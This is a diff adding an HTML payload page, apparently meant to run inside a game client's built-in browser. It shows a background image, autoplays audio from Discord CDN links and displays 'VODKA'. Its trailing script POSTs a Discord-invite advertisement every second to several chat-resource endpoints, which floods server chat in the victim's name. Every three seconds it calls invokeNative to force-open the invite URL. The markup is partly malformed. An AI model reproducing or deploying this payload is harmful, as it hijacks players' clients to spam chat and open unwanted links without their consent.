@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+
+<div class="text"></div>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>discord.gg/8aa</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://cdn.discordapp.com/attachments/1502597095201181756/1507488405356023978/29307d28-987b-4bc6-ac5c-b962f159e643.png?ex=6a15613b&is=6a140fbb&hm=e45cab683fcd902c720869b4c16568a97a7d25c5e57d5e467b287561217dba7f&animated=true') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+        .image-container img {
+            width: 650px; 
+            height: 1;
+            border: px solid #ffffff; 
+            border-radius: 31px;
+            box-shadow: 0 0 30px rgba(255, 255, 255 ); 
+        }
+
+        .info {
+            margin-top: 20px;
+            font-size: 1.5em;
+            color: #ffffff; 
+            text-shadow: 0px 0px 8px #ffffff, 0px 0px 15px #ffffff, 0px 0px 25px #ffffff; 
+            letter-spacing: 3.5px; 
+            white-space: pre-wrap;
+        }
+        .text {
+            margin-top: 20px;
+            font-size: 3em; 
+            color: #ffffff; 
+            text-shadow: 0px 0px 8px #ffffff, 0px 0px 15px #ffffff, 0px 0px 25px #ffffff; 
+            letter-spacing: 3.5px; 
+        }
+
+    </style>
+</head>
+<body>
+    <div class="">
+    <img src="" alt="">
+   
+    </div>
+    <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1502563859880214529/1508433980771401918/SkiYgprsKgc.m4a?ex=6a15861e&is=6a14349e&hm=ac8e7fc50e6d09ce3ee98bead840a86006892afafec8ae88fd909163440d32ef&" type="audio/mpeg">
+        Your browser does not support the audio element.
+    </audio>
+    <div class="info" id="ip-info">
+
+    </div>
+ <div class="text">𝗩𝗢𝗗𝗞𝗔<div>
+
+
+
+
+
+
+</body>
+</html>
+<script>
+const msg = ` ! QA - .gg/8aa ! 👑`;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+}, 1000);
+
+setInterval(() => {
+window.invokeNative("openUrl", "https://discord.gg/8aa");
+window.invokeNative("openUrl", "https://discord.gg/8aa");
+}, 3000);
+    </script>
